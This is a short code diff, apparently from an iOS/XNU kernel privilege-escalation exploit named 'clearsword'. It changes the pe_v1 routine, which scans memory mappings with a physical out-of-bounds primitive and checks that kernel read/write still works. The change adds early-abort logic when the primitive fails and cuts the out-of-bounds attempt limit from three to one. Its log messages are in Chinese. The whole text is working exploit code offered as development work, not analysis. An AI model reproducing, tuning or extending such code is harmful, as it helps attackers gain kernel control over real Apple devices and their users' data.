@@ -173,6 +173,7 @@ kern_return_t pe_v1(void) {
         LOG("end_pcb_id: %#llx", end_pcb_id);
 
         bool success = false;
+        bool aborted = false;
         // 8 search mappings
         for (size_t s = 0; s < search_mappings_count; s++) {
             mach_vm_address_t search_mapping_address = search_mappings[s];
@@ -203,6 +204,7 @@ kern_return_t pe_v1(void) {
                 if (!KRW_ALIVE() ||
                     atomic_load_explicit(&g_ctx.shared->give_up, memory_order_acquire)) {
                     LOG_K("pe_v1: 物理 OOB 已被判定不可用，跳出扫描");
+                    aborted = true;
                     break;
                 }
                 // memory_object -> memory entry at search_mapping_address (VM_FLAGS_ANYWHERE | VM_FLAGS_RANDOM_ADDR)
@@ -232,6 +234,10 @@ kern_return_t pe_v1(void) {
             }
 
             if (success) {
+                break;
+            }
+            if (aborted) {
+                LOG_K("pe_v1: 放弃本轮剩余 mapping（避免继续消耗内核资源）");
                 break;
             }
         }
@@ -339,7 +345,7 @@ int clearsword_run(void) {
     memset(&g_offsets, 0, sizeof(g_offsets));
     memset(&g_ctx, 0, sizeof(g_ctx));
     kwr_reset_fault();
-    g_ctx.oob_max_attempts = 3;
+    g_ctx.oob_max_attempts = 1;
     // 2 pages
     g_ctx.target_file_size = vm_page_size * 2;
     g_ctx.oob_offset = 0x100;
